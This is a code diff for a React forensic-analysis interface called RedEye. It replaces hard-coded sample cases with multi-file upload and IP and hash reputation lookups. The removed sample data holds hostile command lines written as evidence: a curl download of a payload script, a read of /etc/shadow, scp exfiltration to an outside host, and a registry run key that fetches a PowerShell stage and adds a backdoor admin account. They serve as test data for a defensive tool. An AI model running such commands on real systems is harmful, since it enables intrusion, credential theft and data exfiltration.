@@ -113,59 +113,11 @@ type ChatMessage = {
   citations?: ForensicEvent[];
 };
 
-const CASE_PRESETS: {
-  id: string;
-  title: string;
-  subtitle: string;
+type UploadArtifactItem = {
   filename: string;
-  badge: string;
-  content: string;
-}[] = [
-  {
-    id: "ssh-exfil",
-    title: "Case 01 · SSH Intrusion & Exfiltration",
-    subtitle: "Brute force → valid logon → bash/curl → sudo → tar archive transfer",
-    filename: "auth_intrusion.log",
-    badge: "LOG",
-    content: `2026-12-10T02:11:04Z prod-web-01 sshd: Failed password for invalid user admin from 185.220.101.5 port 44120 ssh2
-2026-12-10T02:11:18Z prod-web-01 sshd: Failed password for root from 185.220.101.5 port 44129 ssh2
-2026-12-10T02:11:31Z prod-web-01 sshd: Failed password for root from 45.227.254.20 port 51004 ssh2
-2026-12-10T02:11:45Z prod-web-01 sshd: Failed password for root from 45.227.254.20 port 51018 ssh2
-2026-12-10T02:12:02Z prod-web-01 sshd: Accepted password for admin from 45.227.254.20 port 51033 ssh2
-2026-12-10T02:13:10Z prod-web-01 shell: /bin/bash -c "curl -O http://185.120.12.3/payload.sh" user=admin
-2026-12-10T02:14:22Z prod-web-01 sudo: admin : TTY=pts/0 ; USER=root ; COMMAND=/bin/cat /etc/shadow
-2026-12-10T02:15:05Z prod-web-01 cron: persistence cron job added */5 * * * * /tmp/.beacon
-2026-12-10T02:16:40Z prod-web-01 transfer: tar -czf /tmp/users_pii.tar.gz && scp /tmp/users_pii.tar.gz 185.120.12.3:/loot/ exfiltration complete
-2026-12-10T02:17:12Z prod-web-01 bash: bash_history cleared for indicator removal`,
-  },
-  {
-    id: "win-reg",
-    title: "Case 02 · Registry & Autostart Persistence",
-    subtitle: "Windows Run-key persistence, cmd.exe payload & hidden admin account",
-    filename: "persistence_hive.reg",
-    badge: "REG",
-    content: `Windows Registry Editor Version 5.00
-
-[HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run]
-"SecurityUpdater"="powershell.exe -nop -w hidden -c curl http://203.11.54.77/stage2.ps1"
-"AudioDriver"="C:\\\\Windows\\\\System32\\\\svchost.exe"
-
-[HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\EvilSvc]
-"ImagePath"="cmd.exe /c net user backdoor_admin P@ss!23 /add && sc start EvilSvc"
-"Start"=dword:00000002`,
-  },
-  {
-    id: "ransom-json",
-    title: "Case 03 · Ransomware Hash & C2 Tunnel",
-    subtitle: "LockBit/CobaltStrike hashes, DNS tunneling & mass encryption JSONL",
-    filename: "edr_telemetry.jsonl",
-    badge: "JSON",
-    content: `{"timestamp":"2026-12-10T03:04:11Z","host":"fin-ws-09","user":"jdoe","sourceIp":"193.188.22.56","detail":"Outbound DNS tunneling detected toward darkops.c2-relay.net"}
-{"timestamp":"2026-12-10T03:05:02Z","host":"fin-ws-09","user":"jdoe","detail":"Dropped binary hash 4a5e1e4ca3261730d114f201d120a11a executed via powershell.exe"}
-{"timestamp":"2026-12-10T03:06:19Z","host":"fin-ws-09","user":"Administrator","detail":"Privilege escalation run as admin with payload hash 275a021b1b46522c07ef9c80d4141d8c"}
-{"timestamp":"2026-12-10T03:07:45Z","host":"fin-ws-09","user":"Administrator","detail":"Mass file rename to .locked with DECRYPT_FILES ransomware note dropped"}`,
-  },
-];
+  content?: string;
+  content_base64?: string;
+};
 
 const RISK_PILL: Record<ForensicEvent["riskLevel"], string> = {
   critical: "border-rose-500/70 bg-rose-500/15 text-rose-300",
@@ -176,8 +128,10 @@ const RISK_PILL: Record<ForensicEvent["riskLevel"], string> = {
 
 export function RedEye() {
   const fileInputRef = useRef<HTMLInputElement>(null);
-  const [filename, setFilename] = useState(CASE_PRESETS[0].filename);
-  const [rawText, setRawText] = useState(CASE_PRESETS[0].content);
+  const [filename, setFilename] = useState("evidence.log");
+  const [rawText, setRawText] = useState("");
+  const [stagedFiles, setStagedFiles] = useState<UploadArtifactItem[]>([]);
+  const [abuseIpdbKey, setAbuseIpdbKey] = useState("");
   const [lens, setLens] = useState<ForensicLens>("timeline");
   const [analysis, setAnalysis] = useState<ForensicAnalysis | null>(null);
   const [selectedEventId, setSelectedEventId] = useState<string | null>(null);
@@ -196,9 +150,10 @@ export function RedEye() {
   const [intakeOpen, setIntakeOpen] = useState(true);
 
   const runAnalysis = async (payload: {
-    filename: string;
+    filename?: string;
     content?: string;
     content_base64?: string;
+    files?: UploadArtifactItem[];
   }) => {
     setLoading(true);
     setError(null);
@@ -206,7 +161,10 @@ export function RedEye() {
       const res = await fetch(`${API_BASE}/api/eye/analyze`, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
+        body: JSON.stringify({
+          ...payload,
+          abuseipdb_key: abuseIpdbKey.trim() ? abuseIpdbKey.trim() : undefined,
+        }),
       });
       const data = await res.json();
       if (!res.ok) {
@@ -228,25 +186,40 @@ export function RedEye() {
     }
   };
 
-  const handleFile = (file: File) => {
-    setFilename(file.name);
-    const isBinary = file.name.toLowerCase().endsWith(".pcap");
-    const reader = new FileReader();
-    if (isBinary) {
-      reader.onload = () => {
-        const res = String(reader.result || "");
-        const b64 = res.includes(",") ? res.split(",", 2)[1] : res;
-        runAnalysis({ filename: file.name, content_base64: b64 });
-      };
-      reader.readAsDataURL(file);
-    } else {
-      reader.onload = () => {
-        const txt = String(reader.result || "");
-        setRawText(txt);
-        runAnalysis({ filename: file.name, content: txt });
-      };
-      reader.readAsText(file);
+  const readOneFile = (file: File): Promise<UploadArtifactItem> =>
+    new Promise((resolve) => {
+      const lower = file.name.toLowerCase();
+      const isBinary = lower.endsWith(".pcap") || lower.endsWith(".pcapng");
+      const reader = new FileReader();
+      if (isBinary) {
+        reader.onload = () => {
+          const res = String(reader.result || "");
+          const b64 = res.includes(",") ? res.split(",", 2)[1] : res;
+          resolve({ filename: file.name, content_base64: b64 });
+        };
+        reader.readAsDataURL(file);
+      } else {
+        reader.onload = () => {
+          resolve({ filename: file.name, content: String(reader.result || "") });
+        };
+        reader.readAsText(file);
+      }
+    });
+
+  const handleFiles = async (fileList: FileList | null) => {
+    if (!fileList || fileList.length === 0) return;
+    const loaded = await Promise.all(Array.from(fileList).slice(0, 12).map(readOneFile));
+    if (loaded.length === 1 && !rawText.trim() && stagedFiles.length === 0) {
+      setFilename(loaded[0].filename);
+      if (loaded[0].content !== undefined) setRawText(loaded[0].content);
+      await runAnalysis(loaded[0]);
+      return;
     }
+    setStagedFiles((prev) => {
+      const map = new Map(prev.map((x) => [x.filename, x]));
+      for (const item of loaded) map.set(item.filename, item);
+      return Array.from(map.values());
+    });
   };
 
   const generateReport = async () => {
@@ -358,8 +331,8 @@ export function RedEye() {
               Artifact ingestion, SHA-256 chain of custody, MITRE correlation &amp; RAG analysis.
             </h1>
             <p className="text-xs md:text-sm text-zinc-400">
-              Supports LOG, JSON/JSONL, CSV, Windows .REG, XML/EVTX, and classic .PCAP captures
-              with behavioral outlier scoring, IOC reputation intelligence, and human-reviewed reports.
+              Supports LOG, JSON/JSONL, CSV, Windows .REG, XML/EVTX, and binary .PCAP / .PCAPNG captures
+              with behavioral outlier scoring, live Shodan InternetDB &amp; MalwareBazaar IOC lookups, and human-reviewed reports.
             </p>
           </div>
 
@@ -376,16 +349,17 @@ export function RedEye() {
               onClick={() => fileInputRef.current?.click()}
               className="px-4 py-1.5 rounded-full text-xs font-semibold bg-red-600 hover:bg-red-500 text-white shadow-[0_0_24px_-6px_rgba(239,68,68,0.85)]"
             >
-              Upload Artifact File
+              Upload Artifact Files
             </button>
             <input
               ref={fileInputRef}
               type="file"
-              accept=".log,.txt,.csv,.json,.jsonl,.reg,.pcap,.xml"
+              multiple
+              accept=".log,.txt,.csv,.json,.jsonl,.reg,.pcap,.pcapng,.xml"
               className="hidden"
               onChange={(e) => {
-                const f = e.target.files?.[0];
-                if (f) handleFile(f);
+                handleFiles(e.target.files);
+                e.target.value = "";
               }}
             />
           </div>
@@ -440,63 +414,63 @@ export function RedEye() {
         )}
       </section>
 
-      {/* Evidence Intake & Case Presets */}
+      {/* Multi-Artifact Evidence Intake */}
       {intakeOpen && (
         <section className="rounded-xl border border-zinc-800 bg-zinc-950/75 p-4 md:p-5 space-y-4">
-          <div className="grid grid-cols-1 md:grid-cols-3 gap-3">
-            {CASE_PRESETS.map((preset) => (
-              <button
-                key={preset.id}
-                onClick={() => {
-                  setFilename(preset.filename);
-                  setRawText(preset.content);
-                  runAnalysis({
-                    filename: preset.filename,
-                    content: preset.content,
-                  });
-                }}
-                disabled={loading}
-                className="rounded-lg border border-zinc-800 bg-zinc-900/45 hover:border-red-500/60 p-3.5 text-left transition-all space-y-1.5"
-              >
-                <div className="flex items-center justify-between gap-2">
-                  <span className="text-xs font-semibold text-zinc-100">
-                    {preset.title}
-                  </span>
-                  <span className="font-mono text-[10px] px-1.5 py-0.5 rounded bg-red-500/10 text-red-300 border border-red-500/30">
-                    {preset.badge}
-                  </span>
-                </div>
-                <p className="text-[11px] text-zinc-400 leading-snug">
-                  {preset.subtitle}
-                </p>
-              </button>
-            ))}
-          </div>
-
           <div
             onDragOver={(e) => e.preventDefault()}
             onDrop={(e) => {
               e.preventDefault();
-              const f = e.dataTransfer.files?.[0];
-              if (f) handleFile(f);
+              handleFiles(e.dataTransfer.files);
             }}
-            className="rounded-lg border border-dashed border-zinc-700/80 bg-zinc-900/30 p-3 space-y-2.5"
+            className="rounded-lg border border-dashed border-zinc-700/80 bg-zinc-900/30 p-3.5 space-y-3"
           >
             <div className="flex flex-wrap items-center justify-between gap-2 text-xs">
-              <div className="flex items-center gap-2">
+              <div className="flex flex-wrap items-center gap-2">
                 <span className="font-mono text-[11px] uppercase text-zinc-500">
                   Artifact Name:
                 </span>
                 <input
                   value={filename}
                   onChange={(e) => setFilename(e.target.value)}
-                  className="rounded border border-zinc-800 bg-zinc-950 px-2.5 py-1 font-mono text-xs text-zinc-200 w-48 focus:border-red-500/60 focus:outline-none"
+                  className="rounded border border-zinc-800 bg-zinc-950 px-2.5 py-1 font-mono text-xs text-zinc-200 w-44 focus:border-red-500/60 focus:outline-none"
+                />
+                <input
+                  type="password"
+                  value={abuseIpdbKey}
+                  onChange={(e) => setAbuseIpdbKey(e.target.value)}
+                  placeholder="Optional AbuseIPDB key (not saved)"
+                  className="rounded border border-zinc-800 bg-zinc-950 px-2.5 py-1 font-mono text-xs text-zinc-200 w-60 focus:border-red-500/60 focus:outline-none"
                 />
               </div>
               <span className="font-mono text-[11px] text-zinc-500">
-                Drop .log / .csv / .json / .reg / .pcap / .xml here or paste below
+                Drop .log / .csv / .json / .reg / .pcap / .pcapng / .xml here or paste below
               </span>
             </div>
+
+            {stagedFiles.length > 0 && (
+              <div className="flex flex-wrap items-center gap-1.5">
+                {stagedFiles.map((sf) => (
+                  <span
+                    key={sf.filename}
+                    className="inline-flex items-center gap-1.5 px-2 py-0.5 rounded border border-red-500/40 bg-red-500/10 font-mono text-[11px] text-red-200"
+                  >
+                    {sf.filename}
+                    <button
+                      type="button"
+                      onClick={() =>
+                        setStagedFiles((prev) =>
+                          prev.filter((x) => x.filename !== sf.filename),
+                        )
+                      }
+                      className="text-red-300/70 hover:text-white"
+                    >
+                      ×
+                    </button>
+                  </span>
+                ))}
+              </div>
+            )}
 
             <textarea
               value={rawText}
@@ -504,13 +478,26 @@ export function RedEye() {
               rows={6}
               spellCheck={false}
               className="w-full rounded border border-zinc-800 bg-zinc-950/80 p-3 font-mono text-xs text-zinc-200 focus:border-red-500/60 focus:outline-none"
-              placeholder="Paste raw forensic log lines, JSON events, CSV rows, XML, or Windows .reg contents..."
+              placeholder="Paste raw syslog / auth logs, JSON/JSONL events, CSV rows, XML/EVTX, or Windows .reg contents, or drag & drop capture files above..."
             />
 
-            <div className="flex items-center justify-end">
+            <div className="flex flex-wrap items-center justify-between gap-2">
+              <span className="font-mono text-[11px] text-zinc-500">
+                Live enrichment: Shodan InternetDB + MalwareBazaar run automatically on extracted public IPs &amp; file hashes.
+              </span>
               <button
-                onClick={() => runAnalysis({ filename, content: rawText })}
-                disabled={loading || !rawText.trim()}
+                onClick={() => {
+                  const combinedFiles = [...stagedFiles];
+                  if (rawText.trim()) {
+                    combinedFiles.unshift({ filename: filename || "evidence.log", content: rawText });
+                  }
+                  if (combinedFiles.length > 1) {
+                    runAnalysis({ files: combinedFiles });
+                  } else if (combinedFiles.length === 1) {
+                    runAnalysis(combinedFiles[0]);
+                  }
+                }}
+                disabled={loading || (!rawText.trim() && stagedFiles.length === 0)}
                 className="px-6 py-2 rounded-full text-xs md:text-sm font-semibold bg-red-600 hover:bg-red-500 text-white shadow-[0_0_28px_-6px_rgba(239,68,68,0.85)] disabled:opacity-50"
               >
                 {loading ? "Analyzing Evidence..." : "Run Forensic Pipeline →"}
